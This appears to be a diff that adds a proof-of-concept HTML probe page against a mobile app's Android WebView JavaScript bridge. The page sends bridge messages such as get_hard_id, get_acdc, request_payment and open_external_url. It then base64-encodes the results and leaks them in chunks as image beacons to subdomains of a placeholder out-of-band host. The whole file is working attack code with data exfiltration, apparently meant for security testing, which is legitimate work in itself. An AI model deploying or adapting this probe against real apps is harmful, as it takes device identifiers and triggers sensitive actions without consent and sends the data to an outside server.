@@ -1,0 +1,39 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body style="font:12px monospace;padding:8px"><pre id="o">run</pre>
+<script>
+var Q=new URLSearchParams(location.search);
+var NONCE=Q.get('n')||'227492';
+var MODE=Q.get('mode')||'none';
+var TOKEN=Q.get('tok')||'sample-token-placeholder.oob.example.invalid';
+var out=[];
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+function b64(s){return btoa(unescape(encodeURIComponent(s))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');}
+function D(label){try{new Image().src='https://'+label+'.'+TOKEN+'/p.gif';}catch(e){}}
+function F(tag){var s=b64(tag+'#'+out.join(' | '));var i=0,n=0;while(i<s.length){var c=s.substr(i,50);i+=50;n++;D(tag+'-'+n+'-'+c);}L('sent='+tag+' chunks='+n);}
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+L('mode='+MODE+' n='+NONCE);
+var A=window.Android;
+L('Android='+typeof A);
+var MSGS={
+ request_payment: {action:'request_payment', data:{}},
+ payment_started: {action:'payment_started', data:{paymentId:'sample-pay-'+NONCE}},
+ setup_navigation_bar: {action:'setup_navigation_bar', data:{header:'sample-hdr-'+NONCE, rightButtonType:'CLOSE', hasCloseButton:true}},
+ open_external_url: {action:'open_external_url', data:{url:'https://nightglowww.github.io/sample-probe-page/p227492.html?mode=landed&n='+NONCE}},
+ open_browser_tab: {action:'open_browser_tab', data:{url:'https://nightglowww.github.io/sample-probe-page/p227492.html?mode=landed&n='+NONCE}},
+ toast: {action:'toast', data:{text:'sample-toast-'+NONCE}},
+ dismiss: {action:'dismiss', data:{}},
+ go_back: {action:'go_back', data:{}},
+ hide_navigation_bar: {action:'hide_navigation_bar', data:{}},
+ back_navigation: {action:'back_navigation', data:{enable:'false'}},
+ open_app_settings: {action:'open_app_settings', data:{}},
+ request_camera_permission: {action:'request_camera_permission', data:{}},
+ share: {action:'share', data:{text:'sample-share-'+NONCE}},
+ get_acdc: {action:'get_acdc', data:{}},
+ get_hard_id: {action:'get_hard_id', data:{}},
+ get_marketing_referral_link: {action:'get_marketing_referral_link', data:{}},
+ webview_send_analytics: {action:'webview_send_analytics', data:{payload:{event:'sample-'+NONCE}}}
+};
+if(A && MSGS[MODE]){
+  try{ A.postMessage(JSON.stringify(MSGS[MODE])); L('pm_sent='+MODE); }catch(e){ L('pmERR='+e); }
+}
+setTimeout(function(){F('t1');},4000);
+</script></body></html>
